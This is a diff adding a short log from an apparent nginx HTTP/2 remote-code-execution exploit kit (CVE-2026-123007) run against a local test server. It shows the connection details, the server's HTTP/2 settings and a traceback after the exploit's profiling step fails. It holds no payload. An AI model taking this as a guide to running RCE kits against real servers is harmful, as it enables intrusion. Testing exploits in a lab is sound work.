@@ -1,0 +1,19 @@
+16:02:08 INFO starting exploit: target=https://127.0.0.1:19443 profile=golden-nginx-1.31.8-debian13-amd64 candidate_profiles=1 command_bytes=2
+16:02:08 DEBUG TCP connected: endpoint=('127.0.0.1', 19443) tuned=True MSS=1460 receive_window=262144
+16:02:08 INFO TLS connected: version=TLSv1.3 cipher=TLS_AES_256_GCM_SHA384 ALPN=h2
+16:02:08 INFO starting in-band HTTP/2 target profiling and window setup
+16:02:08 DEBUG server HTTP/2 SETTINGS: [[3, 128], [4, 65536], [5, 16777215]]
+16:02:23 ERROR exploit failed after 15.24s: runtime HTTP profile failed; connection=open
+Traceback (most recent call last):
+  File "/root/phase10_tx/kit/nginx-h2-rce-kit/third_party/CVE-2026-123007/exploit/nginx_rce/cli.py", line 126, in main
+    result = run_exploit(config)
+             ^^^^^^^^^^^^^^^^^^^
+  File "/root/phase10_tx/kit/nginx-h2-rce-kit/third_party/CVE-2026-123007/exploit/nginx_rce/runner.py", line 12, in run_exploit
+    session, send_window, next_stream = bootstrap(config)
+                                        ^^^^^^^^^^^^^^^^^
+  File "/root/phase10_tx/kit/nginx-h2-rce-kit/third_party/CVE-2026-123007/exploit/nginx_rce/bootstrap.py", line 47, in bootstrap
+    wait_for(
+  File "/root/phase10_tx/kit/nginx-h2-rce-kit/third_party/CVE-2026-123007/exploit/nginx_rce/protocol.py", line 599, in wait_for
+    raise RuntimeError(f"{label} failed; connection={session.end}")
+RuntimeError: runtime HTTP profile failed; connection=open
+EXIT=1
